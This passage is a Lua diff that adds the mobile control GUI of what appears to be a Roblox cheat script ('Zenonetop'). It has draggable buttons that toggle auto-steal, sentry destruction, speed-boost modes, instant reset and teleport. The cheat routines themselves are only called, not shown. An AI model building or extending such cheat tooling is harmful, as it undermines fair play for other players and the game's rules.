+	c.CornerRadius = rad
+	c.Parent = btn
+	-- đồng bộ ảnh nền / dim
+	for _, ch in ipairs(btn:GetChildren()) do
+ if ch:IsA("ImageLabel") or (ch:IsA("Frame") and ch.Name ~= "BtnTextOverlay") then
+ for _, sub in ipairs(ch:GetChildren()) do
+ if sub:IsA("UICorner") then pcall(function() sub:Destroy() end) end
+ end
+ local c2 = Instance.new("UICorner")
+ c2.Name = "ShapeCorner"
+ c2.CornerRadius = rad
+ c2.Parent = ch
+ end
+	end
+end
+
+function applyCornerToChildren(btn, shape)
+	if not btn then return end
+	shape = shape or St.btnShape or "Square"
+	local rad
+	if shape == "Round" then rad = UDim.new(1, 0)
+	elseif shape == "Box" then rad = UDim.new(0, 12)
+	elseif shape == "Pill" then rad = UDim.new(0, 16)
+	else rad = UDim.new(0, 2)
+	end
+	for _, ch in ipairs(btn:GetChildren()) do
+ if ch:IsA("ImageLabel") or (ch:IsA("Frame") and ch.Name ~= "BtnTextOverlay") then
+ for _, sub in ipairs(ch:GetChildren()) do
+ if sub:IsA("UICorner") then pcall(function() sub:Destroy() end) end
+ end
+ local c = Instance.new("UICorner")
+ c.Name = "ShapeCorner"
+ c.CornerRadius = rad
+ c.Parent = ch
+ end
+	end
+end
+
+local MOB_BTN_IMAGE_IDS = {
+	126832513729779, 81347949983999, 76940707345653, 100648743625857,
+	73857705647948, 86237559415852, 81474116937197, 86668822094069,
+	108384375206363, 86791880986403, 126414648469223,
+}
+function applyEmpireBtnBg(btn, index)
+	if not btn then return end
+	local old = btn:FindFirstChild("BtnBgImage")
+	if old then old:Destroy() end
+	local list = MOB_BTN_IMAGE_IDS
+	local id = list[((tonumber(index) or 1) - 1) % #list + 1]
+	if not id or id <= 0 then return end
+	-- nền đậm hơn (ZENONETOP style) nhưng chữ vẫn đọc được
+	btn.BackgroundTransparency = 0.35
+	btn.BackgroundColor3 = Color3.fromRGB(8, 8, 12)
+	local bgImg = Instance.new("ImageLabel")
+	bgImg.Name = "BtnBgImage"
+	bgImg.BackgroundTransparency = 1
+	bgImg.Image = "rbxassetid://" .. tostring(id)
+	bgImg.ImageTransparency = 0.08 -- đậm hơn (thấp = rõ ảnh hơn)
+	bgImg.ScaleType = Enum.ScaleType.Crop
+	bgImg.Size = UDim2.new(1, 0, 1, 0)
+	bgImg.ZIndex = (btn.ZIndex or 1)
+	bgImg.Active = false
+	bgImg.Selectable = false
+	bgImg.Parent = btn
+	-- lớp tối nhẹ để chữ trắng nổi
+	local dim = Instance.new("Frame")
+	dim.Name = "BtnDim"
+	dim.Size = UDim2.new(1, 0, 1, 0)
+	dim.BackgroundColor3 = Color3.new(0, 0, 0)
+	dim.BackgroundTransparency = 0.45
+	dim.BorderSizePixel = 0
+	dim.ZIndex = (btn.ZIndex or 1) + 1
+	dim.Active = false
+	dim.Selectable = false
+	dim.Parent = btn
+	local rad = UDim.new(1, 0)
+	if St.btnShape == "Box" then rad = UDim.new(0, 10)
+	elseif St.btnShape == "Square" then rad = UDim.new(0, 4)
+	end
+	local c = Instance.new("UICorner")
+	c.CornerRadius = rad
+	c.Parent = bgImg
+	local c2 = Instance.new("UICorner")
+	c2.CornerRadius = rad
+	c2.Parent = dim
+	-- chữ trên cùng
+	btn.TextTransparency = 0
+	btn.TextStrokeTransparency = 0.4
+	btn.TextStrokeColor3 = Color3.new(0, 0, 0)
+	pcall(function() btn.ZIndex = math.max(btn.ZIndex or 1, 100) end)
+	-- Empire gradient stroke on button
+	local st = btn:FindFirstChildOfClass("UIStroke")
+	if st and not st:FindFirstChild("EmpireOutlineGrad") then
+ st.Thickness = 1.6
+ st.Transparency = 0.1
+ local g = Instance.new("UIGradient")
+ g.Name = "EmpireOutlineGrad"
+ g.Color = ColorSequence.new({
+ ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 255, 255)),
+ ColorSequenceKeypoint.new(0.35, Color3.fromRGB(255, 80, 180)),
+ ColorSequenceKeypoint.new(0.7, Color3.fromRGB(180, 80, 255)),
+ ColorSequenceKeypoint.new(1, Color3.fromRGB(255, 255, 255)),
+ })
+ g.Parent = st
+ task.spawn(function()
+ local t0 = tick()
+ while st and st.Parent do
+ g.Rotation = ((tick() - t0) * 50) % 360
+ task.wait(0.04)
+ end
+ end)
+	end
+end
+
+----------------------------------------------------------------
+-- SPEED V2 MODE BAR (full GUI from ZENONETOP Clean) — 3 mode
+----------------------------------------------------------------
+local v2BarButtons = {}
+function _G.ZenonetopBuildV2ModeBar()
+	pcall(function()
+ local old = PlayerGui:FindFirstChild("ZenonetopV2ModeBar")
+ if old then old:Destroy() end
+	end)
+	if not St.mobileBtns then return end
+ local sc = math.clamp(tonumber(St.btnScale) or 1, 0.3, 2)
+	local modeBase = tonumber(St.btnSizes and St.btnSizes.mode) or 50
+	-- Size: Speed 3Mode tăng CHIỀU CAO (height), width giữ vừa đủ chữ
+	local V2_BTN_H = math.max(28, math.floor(modeBase * sc))
+	local V2_BTN_W = math.max(72, math.floor(88 * sc)) -- rộng ổn định, không phình theo size
+	local V2_CORNER = 12	local MODE_COLORS = {
+ Normal = {
+ onBg = Color3.fromRGB(255, 200, 210), onTxt = Color3.fromRGB(30, 20, 30),
+ offBg = Color3.fromRGB(255, 255, 255), offTxt = Color3.fromRGB(25, 25, 30),
+ stroke = Color3.fromRGB(255, 160, 180),
+ },
+ Lagger = {
+ onBg = Color3.fromRGB(255, 200, 210), onTxt = Color3.fromRGB(30, 20, 30),
+ offBg = Color3.fromRGB(255, 255, 255), offTxt = Color3.fromRGB(25, 25, 30),
+ stroke = Color3.fromRGB(255, 160, 180),
+ },
+ Custom = {
+ onBg = Color3.fromRGB(255, 200, 210), onTxt = Color3.fromRGB(30, 20, 30),
+ offBg = Color3.fromRGB(255, 255, 255), offTxt = Color3.fromRGB(25, 25, 30),
+ stroke = Color3.fromRGB(255, 160, 180),
+ },
+	}
+	local gui = Instance.new("ScreenGui")
+	gui.Name = "ZenonetopV2ModeBar"
+	gui.ResetOnSpawn = false
+	gui.IgnoreGuiInset = true
+	gui.DisplayOrder = 95
+	gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+	gui.Parent = PlayerGui
+	v2BarButtons = {}
+	local function styleV2Btn(btn, modeName, active)
+ local col = MODE_COLORS[modeName] or MODE_COLORS.Normal
+ btn.BackgroundColor3 = active and col.onBg or col.offBg
+ btn.TextColor3 = active and col.onTxt or col.offTxt
+ local st = btn:FindFirstChildOfClass("UIStroke")
+ if st then
+ st.Color = active and col.stroke or Color3.fromRGB(210, 210, 220)
+ st.Transparency = active and 0.15 or 0.35
+ st.Thickness = active and 1.5 or 1
+ end
+	end
+	local function posFromSaved(modeName, order)
+ local key = "V2_" .. modeName
+ local t = St._btnPos and St._btnPos[key]
+ if type(t) == "table" and t[1] ~= nil then
+ return UDim2.new(t[1], t[2], t[3], t[4])
+ end
+ local gap = 10
+ local total = (V2_BTN_W + gap) * 3 - gap
+ return UDim2.new(0.5, -total / 2 + (order - 1) * (V2_BTN_W + gap), 1, -118)
+	end
+	local function saveV2Pos(modeName, holder)
+ St._btnPos = St._btnPos or {}
+ St._btnPos["V2_" .. modeName] = {
+ holder.Position.X.Scale, holder.Position.X.Offset,
+ holder.Position.Y.Scale, holder.Position.Y.Offset,
+ }
+ pcall(saveCfg)
+	end
+	local function makeV2ModeBtn(modeName, label, order)
+ local holder = Instance.new("Frame")
+ holder.Name = "V2MH_" .. modeName
+ holder.Size = UDim2.new(0, V2_BTN_W, 0, V2_BTN_H)
+ holder.Position = posFromSaved(modeName, order)
+ holder.BackgroundTransparency = 1
+ holder.BorderSizePixel = 0
+ holder.ZIndex = 10
+ holder.Active = true
+ holder.Parent = gui
+ local btn = Instance.new("TextButton")
+ btn.Name = "V2Bar_" .. modeName
+ btn.Size = UDim2.new(1, 0, 1, 0)
+ btn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ btn.Text = label
+ btn.TextColor3 = Color3.fromRGB(25, 25, 30)
+ btn.Font = Enum.Font.GothamBlack
+ btn.TextSize = 13
+ btn.AutoButtonColor = false
+ btn.ZIndex = 12
+ btn.Parent = holder
+ Instance.new("UICorner", btn).CornerRadius = UDim.new(0, V2_CORNER)
+ local st = Instance.new("UIStroke", btn)
+ st.Thickness = 1
+ st.Transparency = 0.35
+ st.Color = Color3.fromRGB(210, 210, 220)
+ st.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+ styleV2Btn(btn, modeName, St.activeMode == modeName)
+ local activeInput, pressPos, holderStart = nil, nil, nil
+ local moved, lastClick = false, 0
+ local function runClick()
+ local now = tick()
+ if now - lastClick < 0.08 then return end
+ lastClick = now
+ if type(setActiveMode) == "function" then
+ setActiveMode(modeName)
+ else
+ St.activeMode = modeName
+ end
+ for n, e in pairs(v2BarButtons) do
+ if e and e.btn then styleV2Btn(e.btn, n, n == modeName) end
+ end
+ -- sync old modeRefs if any
+ for n, e in pairs(modeRefs or {}) do
+ if e and e.style then pcall(e.style, n == modeName)
+ elseif e and e.btn then
+ e.btn.BackgroundColor3 = (n == modeName) and Color3.fromRGB(255, 200, 210) or Color3.fromRGB(255, 255, 255)
+ end
+ end
+ end
+ btn.InputBegan:Connect(function(input)
+ if input.UserInputType ~= Enum.UserInputType.Touch and input.UserInputType ~= Enum.UserInputType.MouseButton1 then return end
+ activeInput = input
+ pressPos = input.Position
+ holderStart = holder.Position
+ moved = false
+ input.Changed:Connect(function()
+ if input.UserInputState ~= Enum.UserInputState.End or activeInput ~= input then return end
+ activeInput = nil
+ if not moved then
+ runClick()
+ elseif not St.guiLock then
+ saveV2Pos(modeName, holder)
+ end
+ end)
+ end)
+ btn.Activated:Connect(function()
+ if moved then return end
+ runClick()
+ end)
+ UIS.InputChanged:Connect(function(input)
+ if not activeInput or not pressPos or not holderStart then return end
+ if activeInput.UserInputType == Enum.UserInputType.Touch then
+ if input ~= activeInput then return end
+ elseif activeInput.UserInputType == Enum.UserInputType.MouseButton1 then
+ if input.UserInputType ~= Enum.UserInputType.MouseMovement then return end
+ else return end
+ local dx = input.Position.X - pressPos.X
+ local dy = input.Position.Y - pressPos.Y
+ if math.abs(dx) > 4 or math.abs(dy) > 4 then moved = true end
+ if moved and not St.guiLock then
+ holder.Position = UDim2.new(holderStart.X.Scale, holderStart.X.Offset + dx, holderStart.Y.Scale, holderStart.Y.Offset + dy)
+ end
+ end)
+ v2BarButtons[modeName] = { holder = holder, btn = btn }
+ return btn
+	end
+	makeV2ModeBtn("Normal", "NORMAL", 1)
+	makeV2ModeBtn("Lagger", "LAGGER", 2)
+	makeV2ModeBtn("Custom", "CUSTOM", 3)
+	_G.ZenonetopRefreshV2ModeBar = function()
+ for n, e in pairs(v2BarButtons) do
+ if e and e.btn then styleV2Btn(e.btn, n, St.activeMode == n) end
+ end
+	end
+end
+
+
+function makeModeBtn(name, order)
+	-- Size Speed 3Mode: tăng chiều cao; width ổn định
+	local sc = tonumber(St.btnScale) or 1
+	local modeBase = tonumber(St.btnSizes and St.btnSizes.mode) or 50
+	local V2_CORNER = 12
+	local h = math.max(28, math.floor(modeBase * sc))
+	local w = math.max(72, math.floor(88 * sc))
+	local holder = Instance.new("Frame")
+	holder.Name = "M_" .. name
+	holder.Size = UDim2.new(0, w, 0, h)
+	local gap = 10
+	local total = (w + gap) * 3 - gap
+	holder.Position = UDim2.new(0.5, -total / 2 + (order - 1) * (w + gap), 1, -118)
+	holder.BackgroundTransparency = 1
+	holder.BorderSizePixel = 0
+	holder.ZIndex = 10
+	holder.Active = true
+	holder.Parent = ModeGui
+	-- restore saved pos
+	pcall(function()
+ local p = St._btnPos and St._btnPos["M_" .. name]
+ if type(p) == "table" and p[1] ~= nil then
+ holder.Position = UDim2.new(p[1], p[2], p[3], p[4])
+ end
+	end)
+	local btn = Instance.new("TextButton")
+	btn.Name = "ModeBtn"
+	btn.Size = UDim2.new(1, 0, 1, 0)
+	btn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	btn.Text = name:upper()
+	if name == "Normal" then btn.Text = "NORMAL" end
+	btn.TextColor3 = Color3.fromRGB(25, 25, 30)
+	btn.Font = Enum.Font.GothamBlack
+	btn.TextSize = math.clamp(math.floor(h * 0.36), 11, 14)
+	btn.AutoButtonColor = false
+	btn.ZIndex = 12
+	btn.Active = true
+	btn.Parent = holder
+	local corner = Instance.new("UICorner", btn)
+	corner.CornerRadius = UDim.new(0, V2_CORNER)
+	local st = Instance.new("UIStroke", btn)
+	st.Thickness = 1
+	st.Transparency = 0.35
+	st.Color = Color3.fromRGB(210, 210, 220)
+	st.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	local function styleMode(on)
+ if on then
+ btn.BackgroundColor3 = Color3.fromRGB(255, 200, 210)
+ btn.TextColor3 = Color3.fromRGB(30, 20, 30)
+ st.Color = Color3.fromRGB(255, 160, 180)
+ st.Transparency = 0.1
+ else
+ btn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ btn.TextColor3 = Color3.fromRGB(25, 25, 30)
+ st.Color = Color3.fromRGB(210, 210, 220)
+ st.Transparency = 0.35
+ end
+	end
+	styleMode(St.activeMode == name)
+	local dragging, dragStart, startPos, moved = false, nil, nil, false
+	local movedDistance = 0
+	local TAP_MAX = 22
+	btn.InputBegan:Connect(function(input)
+ if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+ dragging = true
+ moved = false
+ movedDistance = 0
+ dragStart = input.Position
+ startPos = holder.Position
+ end
+	end)
+	btn.InputChanged:Connect(function(input)
+ if not dragging or not dragStart then return end
+ if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+ local d = input.Position - dragStart
+ movedDistance = d.Magnitude
+ if movedDistance > 8 then moved = true end
+ if not St.guiLock and moved then
+ holder.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+ end
+ end
+	end)
+	local function pick()
+ setActiveMode(name)
+ -- refresh all mode styles
+ for n, e in pairs(modeRefs) do
+ if e and e.btn and e.style then
+ e.style(St.activeMode == n)
+ elseif e and e.btn then
+ local on = St.activeMode == n
+ e.btn.BackgroundColor3 = on and Color3.fromRGB(255, 200, 210) or Color3.fromRGB(255, 255, 255)
+ e.btn.TextColor3 = on and Color3.fromRGB(30, 20, 30) or Color3.fromRGB(25, 25, 30)
+ end
+ end
+ styleMode(true)
+	end
+	btn.InputEnded:Connect(function(input)
+ if input.UserInputType ~= Enum.UserInputType.MouseButton1 and input.UserInputType ~= Enum.UserInputType.Touch then return end
+ if not dragging then return end
+ dragging = false
+ if not moved and movedDistance < TAP_MAX then
+ pick()
+ elseif moved and not St.guiLock then
+ savePos(holder, "M_" .. name)
+ end
+ movedDistance = 0
+ dragStart = nil
+	end)
+	btn.MouseButton1Click:Connect(function()
+ if moved then return end
+ pick()
+	end)
+	btn.Activated:Connect(function()
+ if moved then return end
+ pick()
+	end)
+	modeRefs[name] = { holder = holder, btn = btn, style = styleMode }
+end
+
+
+function makeActBtn(key, label, pos, cb)
+	-- Mobile button: dễ bấm — steal/sentry/drop/insta/tp cùng độ nhạy
+	local baseSz = (St.btnSizes[key] or 50)
+	if key == "steal" or key == "sentry" then
+ baseSz = math.max(baseSz, 56)
+	end
+	local sz = math.max(28, math.floor(baseSz * (St.btnScale or 1)))
+	local holder = Instance.new("Frame")
+	holder.Name = "A_" .. key
+	holder.Size = UDim2.new(0, sz, 0, sz)
+	holder.Position = pos
+	holder.BackgroundTransparency = 1
+	holder.Active = true -- nhận touch
+	holder.ZIndex = 50
+	holder.Parent = ActGui
+	local btn = Instance.new("TextButton")
+	btn.Size = UDim2.new(1, 0, 1, 0)
+	btn.BackgroundColor3 = Color3.fromRGB(12, 12, 16)
+	btn.Text = label
+	btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+	btn.TextSize = math.clamp(math.floor(sz * 0.22), 10, 16)
+	btn.Font = Enum.Font.GothamBold
+	btn.TextWrapped = true
+	btn.AutoButtonColor = false
+	btn.Active = true
+	btn.Selectable = true
+	btn.Modal = false
+	btn.ZIndex = 100
+	btn.Parent = holder
+	-- Action buttons: shape từ Settings (Round/Box/Square)
+	applyCorner(btn, St.btnShape)
+	do
+ local oldS = btn:FindFirstChildOfClass("UIStroke")
+ if oldS then oldS:Destroy() end
+ local s = Instance.new("UIStroke")
+ s.Name = "BtnBorder"
+ s.Color = Color3.fromRGB(220, 220, 235)
+ s.Thickness = 2
+ s.Transparency = 0.15
+ s.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+ s.Parent = btn
+	end
+	applyEmpireBtnBg(btn, ({drop=1,insta=2,tp=3,sentry=4,steal=5})[key] or 5)
+	applyCornerToChildren(btn, St.btnShape)
+	local bgImg = btn:FindFirstChild("BtnBgImage")
+	if bgImg then
+ bgImg.Active = false
+ bgImg.Selectable = false
+ bgImg.ZIndex = 0
+	end
+	-- Chữ luôn hiện: TextButton text + label đè trên ảnh
+	btn.TextTransparency = 0
+	btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+	local oldL = btn:FindFirstChild("BtnTextOverlay")
+	if oldL then oldL:Destroy() end
+	local tl = Instance.new("TextLabel")
+	tl.Name = "BtnTextOverlay"
+	tl.BackgroundTransparency = 1
+	tl.Size = UDim2.new(1, -4, 1, -4)
+	tl.Position = UDim2.new(0, 2, 0, 2)
+	tl.Text = label
+	tl.TextColor3 = Color3.fromRGB(255, 255, 255)
+	tl.TextStrokeTransparency = 0.35
+	tl.TextStrokeColor3 = Color3.new(0, 0, 0)
+	tl.Font = Enum.Font.GothamBold
+	tl.TextScaled = true
+	tl.TextWrapped = true
+	tl.ZIndex = (btn.ZIndex or 100) + 5
+	tl.Active = false
+	tl.Parent = btn
+	-- ẩn text gốc tránh double (giữ overlay)
+	btn.TextTransparency = 1
+	local dragging, dragStart, startPos = false, nil, nil
+	local movedDistance = 0
+	local TAP_MAX = 22 -- dễ bấm / dễ kéo hơn
+	local dragThresh = 8 -- kéo nhạy, không nặng
+	btn.InputBegan:Connect(function(input)
+ if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+ dragging = true
+ movedDistance = 0
+ dragStart = input.Position
+ startPos = holder.Position
+ end
+	end)
+	-- UIS global = mượt hơn InputChanged trên button
+	UIS.InputChanged:Connect(function(input)
+ if not dragging or not dragStart then return end
+ if input.UserInputType ~= Enum.UserInputType.MouseMovement and input.UserInputType ~= Enum.UserInputType.Touch then return end
+ local d = input.Position - dragStart
+ movedDistance = d.Magnitude
+ if St.guiLock then return end
+ if movedDistance > dragThresh then
+ holder.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+ end
+	end)
+	btn.InputEnded:Connect(function(input)
+ if input.UserInputType ~= Enum.UserInputType.MouseButton1 and input.UserInputType ~= Enum.UserInputType.Touch then return end
+ if not dragging then return end
+ dragging = false
+ local tapLimit = TAP_MAX
+ -- steal/sentry/drop/insta/tp: dễ bấm hơn
+ if key == "steal" or key == "sentry" or key == "drop" or key == "insta" or key == "tp" then
+ tapLimit = 48
+ end
+ if movedDistance < tapLimit then
+ if cb then
+ btn:SetAttribute("_lastTap", tick())
+ pcall(cb)
+ if key == "sentry" then
+ if _G.ZenonetopRefreshSentryBtn then pcall(_G.ZenonetopRefreshSentryBtn) end
+ elseif key == "steal" then
+ if _G.ZenonetopRefreshStealBtn then pcall(_G.ZenonetopRefreshStealBtn) end
+ end
+ end
+ else
+ if not St.guiLock then
+ savePos(holder, "A_" .. key)
+ end
+ end
+ movedDistance = 0
+ dragStart = nil
+	end)
+	local function backupClick()
+ local last = btn:GetAttribute("_lastTap") or 0
+ if tick() - last < 0.15 then return end
+ btn:SetAttribute("_lastTap", tick())
+ if cb then pcall(cb) end
+ if key == "sentry" and _G.ZenonetopRefreshSentryBtn then pcall(_G.ZenonetopRefreshSentryBtn) end
+ if key == "steal" and _G.ZenonetopRefreshStealBtn then pcall(_G.ZenonetopRefreshStealBtn) end
+	end
+	btn.MouseButton1Click:Connect(backupClick)
+	btn.Activated:Connect(backupClick)
+	-- overlay không chặn click
+	local ov = btn:FindFirstChild("BtnTextOverlay")
+	if ov then ov.Active = false; ov.Selectable = false end
+
+	-- STEAL / SENTRY: phản hồi ngay + màu xanh đậm
+	if key == "steal" or key == "sentry" then
+ local function instantToggle()
+ local last = btn:GetAttribute("_lastTap") or 0
+ if tick() - last < 0.12 then return end
+ btn:SetAttribute("_lastTap", tick())
+ if key == "steal" then
+ local on = not (St.autoSteal == true)
+ if type(setAutoSteal) == "function" then pcall(setAutoSteal, on)
+ elseif type(_G.setAutoSteal) == "function" then pcall(_G.setAutoSteal, on)
+ else
+ St.autoSteal = on
+ autoStealEnabled = on
+ if on and type(startAutoSteal)=="function" then pcall(startAutoSteal)
+ elseif (not on) and type(stopAutoSteal)=="function" then pcall(stopAutoSteal) end
+ end
+ applyActBtnState(btn, St.autoSteal == true, "STEAL\nON", "AUTO\nSTEAL")
+ if _G.ZenonetopRefreshStealBtn then pcall(_G.ZenonetopRefreshStealBtn) end
+ else
+ local on = not (St.destroySentry == true)
+ if type(setDestroySentry) == "function" then pcall(setDestroySentry, on)
+ else St.destroySentry = on end
+ applyActBtnState(btn, St.destroySentry == true, "SENTRY\nON", "SENTRY")
+ if _G.ZenonetopRefreshSentryBtn then pcall(_G.ZenonetopRefreshSentryBtn) end
+ end
+ end
+ btn.MouseButton1Down:Connect(instantToggle)
+ btn.TouchTap:Connect(function() end) -- ensure touch focus
+ -- thay cb để InputEnded cũng dùng logic này
+ cb = instantToggle
+	end
+
+	actRefs[key] = { holder = holder, btn = btn }
+end
+
+function restorePos(holder, key, defaultPos)
+	local t = St._btnPos and St._btnPos[key]
+	if type(t) == "table" and t[1] ~= nil then
+ holder.Position = UDim2.new(tonumber(t[1]) or 0, tonumber(t[2]) or 0, tonumber(t[3]) or 0, tonumber(t[4]) or 0)
+ if t[5] and t[6] then
+ local s = tonumber(t[5])
+ local h = tonumber(t[6])
+ if s and h and s > 10 and h > 10 then
+ holder.Size = UDim2.new(0, s, 0, h)
+ end
+ end
+	elseif defaultPos then
+ holder.Position = defaultPos
+	end
+end
+
+function savePos(holder, key)
+	St._btnPos = St._btnPos or {}
+	St._btnPos[key] = {
+ holder.Position.X.Scale, holder.Position.X.Offset,
+ holder.Position.Y.Scale, holder.Position.Y.Offset,
+ holder.Size.X.Offset, holder.Size.Y.Offset
+	}
+	saveCfg()
+end
+
+function rebuildMobile()
+	for _, e in pairs(modeRefs) do if e.holder then e.holder:Destroy() end end
+	for _, e in pairs(actRefs) do if e.holder then e.holder:Destroy() end end
+	modeRefs, actRefs = {}, {}
+	makeModeBtn("Normal", 1)
+	makeModeBtn("Lagger", 2)
+	makeModeBtn("Custom", 3)
+	-- Full Speed V2 GUI bar
+	pcall(function()
+ if ModeGui then
+ for _, ch in ipairs(ModeGui:GetChildren()) do
+ if ch:IsA("Frame") and tostring(ch.Name):match("^M_") then
+ ch.Visible = false
+ end
+ end
+ end
+ if _G.ZenonetopBuildV2ModeBar then _G.ZenonetopBuildV2ModeBar() end
+ if St.speedOn then
+ currentSpeedValue = getActiveMoveSpeed()
+ pcall(startSpeedBoost)
+ end
+	end)
+	makeActBtn("drop", "DROP", UDim2.new(1, -150, 0.5, -40), function() runDrop() if _G.ZenonetopCounterOnDrop then pcall(_G.ZenonetopCounterOnDrop) end end)
+	makeActBtn("insta", "INSTA\nRESET", UDim2.new(1, -80, 0.5, -40), doInstaReset)
+	makeActBtn("tp", "TP\nDOWN", UDim2.new(1, -80, 0.5, 30), function() doTPDown(true) end)
+	makeActBtn("sentry", "SENTRY", UDim2.new(1, -150, 0.5, 30), function()
+ local on = not (St.destroySentry == true)
+ if type(setDestroySentry) == "function" then
+ setDestroySentry(on)
+ else
+ St.destroySentry = on
+ end
+ if _G.ZenonetopRefreshSentryBtn then pcall(_G.ZenonetopRefreshSentryBtn) end
+	end)
+	makeActBtn("steal", "AUTO\nSTEAL", UDim2.new(1, -150, 0.5, 100), function()
+ local on = not (St.autoSteal == true)
+ if type(setAutoSteal) == "function" then
+ setAutoSteal(on)
+ elseif type(_G.setAutoSteal) == "function" then
+ _G.setAutoSteal(on)
+ else
+ St.autoSteal = on
+ autoStealEnabled = on
+ if on and startAutoSteal then startAutoSteal() elseif stopAutoSteal then stopAutoSteal() end
+ end
+ if _G.ZenonetopRefreshStealBtn then pcall(_G.ZenonetopRefreshStealBtn) end
+ if ToggleRefs and ToggleRefs.autoSteal and ToggleRefs.autoSteal.setVisual then
+ pcall(ToggleRefs.autoSteal.setVisual, St.autoSteal == true)
+ end
+	end)
+	-- restore saved positions
+	for key, e in pairs(actRefs) do
+ if e.holder then restorePos(e.holder, "A_" .. key) end
+	end
+	for key, e in pairs(modeRefs) do
+ if e.holder then restorePos(e.holder, "M_" .. key) end
+	end
+	_G.ZenonetopRefreshModeBar()
+	_G.ZenonetopRefreshSentryBtn()
+	if _G.ZenonetopRefreshStealBtn then pcall(_G.ZenonetopRefreshStealBtn) end
+end
+
+
+
+-- Empire-style: nút ON = xanh đậm rõ, OFF = tối
+function applyActBtnState(btn, on, onText, offText)
+	if not btn then return end
+	on = on and true or false
+	if on then
+ -- Xanh đậm khi BẬT
+ btn.BackgroundColor3 = Color3.fromRGB(0, 130, 45)
+ btn.BackgroundTransparency = 0
+ btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+ if onText then btn.Text = onText end
+ local bgImg = btn:FindFirstChild("BtnBgImage")
+ if bgImg then bgImg.ImageTransparency = 0.75 end
+ local dim = btn:FindFirstChild("BtnDim")
+ if not dim then
+ dim = Instance.new("Frame")
+ dim.Name = "BtnDim"
+ dim.Size = UDim2.new(1, 0, 1, 0)
+ dim.BorderSizePixel = 0
+ dim.ZIndex = (btn.ZIndex or 100) + 1
+ dim.Active = false
+ dim.Parent = btn
+ local dc = Instance.new("UICorner")
+ dc.CornerRadius = UDim.new(0, 8)
+ dc.Parent = dim
+ end
+ dim.BackgroundColor3 = Color3.fromRGB(0, 120, 40)
+ dim.BackgroundTransparency = 0.15
+ dim.Visible = true
+ local tl = btn:FindFirstChild("BtnTextOverlay")
+ if tl then
+ if onText then tl.Text = onText end
+ tl.TextColor3 = Color3.fromRGB(255, 255, 255)
+ tl.TextStrokeTransparency = 0.2
+ tl.ZIndex = (btn.ZIndex or 100) + 6
+ end
+ local st = btn:FindFirstChild("BtnBorder") or btn:FindFirstChildOfClass("UIStroke")
+ if st then st.Color = Color3.fromRGB(40, 255, 100); st.Transparency = 0; st.Thickness = 2.5 end
+	else
+ btn.BackgroundColor3 = C.btnOff or Color3.fromRGB(16, 16, 22)
+ btn.BackgroundTransparency = 0.35
+ btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+ if offText then btn.Text = offText end
+ local bgImg = btn:FindFirstChild("BtnBgImage")
+ if bgImg then bgImg.ImageTransparency = 0.08 end
+ local dim = btn:FindFirstChild("BtnDim")
+ if dim then
+ dim.BackgroundColor3 = Color3.new(0, 0, 0)
+ dim.BackgroundTransparency = 0.45
+ end
+ local tl = btn:FindFirstChild("BtnTextOverlay")
+ if tl then
+ if offText then tl.Text = offText end
+ tl.TextColor3 = Color3.fromRGB(255, 255, 255)
+ tl.TextStrokeTransparency = 0.35
+ end
+ local st = btn:FindFirstChildOfClass("UIStroke")
+ if st then st.Color = Color3.fromRGB(255, 80, 180); st.Transparency = 0.2; st.Thickness = 1.6 end
+	end
+end
+
+function _G.ZenonetopRefreshStealBtn()
+	local e = actRefs and actRefs.steal
+	if not e or not e.holder then return end
+	local show = (St.showStealBtn ~= false)
+	e.holder.Visible = show
+	if e.btn then
+ e.btn.Visible = show
+ applyActBtnState(e.btn, St.autoSteal == true, "STEAL\nON", "AUTO\nSTEAL")
+	end
+end
+
+function _G.ZenonetopRefreshSentryBtn()
+	local e = actRefs and actRefs.sentry
+	if e and e.btn then
+ applyActBtnState(e.btn, St.destroySentry == true, "SENTRY\nON", "SENTRY")
+	end
+end
+
+
+function _G.ZenonetopRefreshModeBar()
+	for n, e in pairs(modeRefs) do
+ if e and e.btn then
+ local on = St.activeMode == n
+ applyCorner(e.btn, "Pill")
+ if on then
+ e.btn.BackgroundColor3 = C.modeOnBg or Color3.fromRGB(255, 20, 147)
+ e.btn.BackgroundTransparency = 0
+ e.btn.TextColor3 = C.modeOnTxt or Color3.fromRGB(255, 255, 255)
+ local tl = e.btn:FindFirstChild("BtnTextOverlay")
+ if tl then
+ tl.TextColor3 = Color3.fromRGB(255, 255, 255)
+ tl.Text = n
+ end
+ local st = e.btn:FindFirstChildOfClass("UIStroke")
+ if st then st.Color = Color3.fromRGB(255, 120, 200); st.Transparency = 0.05 end
+ else
+ e.btn.BackgroundColor3 = C.modeOffBg or Color3.fromRGB(255, 255, 255)
+ e.btn.BackgroundTransparency = 0
+ e.btn.TextColor3 = C.modeOffTxt or Color3.fromRGB(25, 25, 30)
+ local tl = e.btn:FindFirstChild("BtnTextOverlay")
+ if tl then
+ tl.TextColor3 = Color3.fromRGB(25, 25, 30)
+ tl.Text = n
+ end
+ local st = e.btn:FindFirstChildOfClass("UIStroke")
+ if st then st.Color = Color3.fromRGB(200, 200, 210); st.Transparency = 0.2 end
+ end
+ end
+	end
+end
+
+-- Cập nhật size + shape TRỰC TIẾP (không destroy → giữ vị trí kéo)
+_G.ZenonetopForceApplyShape = function(shape)
+	shape = shape or (St and St.btnShape) or "Square"
+	if St then St.btnShape = shape end
+	local refs = actRefs
+	if type(refs) ~= "table" then return end
+	for key, e in pairs(refs) do
+ if e and e.btn then
+ pcall(function()
